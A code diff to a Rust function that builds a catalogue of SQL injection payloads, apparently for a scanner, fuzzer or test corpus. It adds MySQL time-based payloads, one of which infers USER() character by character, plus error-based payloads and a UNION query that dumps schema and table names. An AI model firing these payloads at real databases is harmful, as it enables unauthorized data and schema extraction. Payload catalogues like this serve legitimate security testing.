@@ -360,9 +360,27 @@ fn bases() -> Vec<Base> {
         b("boolean-blind", "1 AND 1=1 -- ", NUM1),
         b("boolean-blind", "1 AND 1=2 -- ", NUM1),
         b("time-based", "1 OR SLEEP(5) -- ", NUM1),
+        b("time-based", "1 RLIKE SLEEP(5)", NUM1),
+        b("time-based", "1 AND (SELECT 1337 FROM (SELECT(SLEEP(10))) x)", NUM1),
+        b(
+            "time-based",
+            "1 AND IF(ASCII(SUBSTRING((SELECT USER()),1,1))>=100,1,SLEEP(3))",
+            NUM1,
+        ),
         b("time-based", "1; WAITFOR DELAY '0:0:5' -- ", NUM1),
         b("out-of-band", "1 OR 1=1 INTO OUTFILE '/tmp/x' -- ", NUM1),
         b("error-based", "1 AND extractvalue(1,concat(0x7e,version())) -- ", NUM1),
+        b(
+            "error-based",
+            "1 AND GTID_SUBSET(CONCAT(0x7e,(SELECT version()),0x7e),1337)",
+            NUM1,
+        ),
+        b("error-based", "1 AND UUID_TO_BIN(version())", NUM1),
+        b(
+            "error-based",
+            "0 UNION SELECT json_arrayagg(concat_ws(0x3a,table_schema,table_name)) FROM information_schema.tables",
+            NUM1,
+        ),
     ]
 }
 
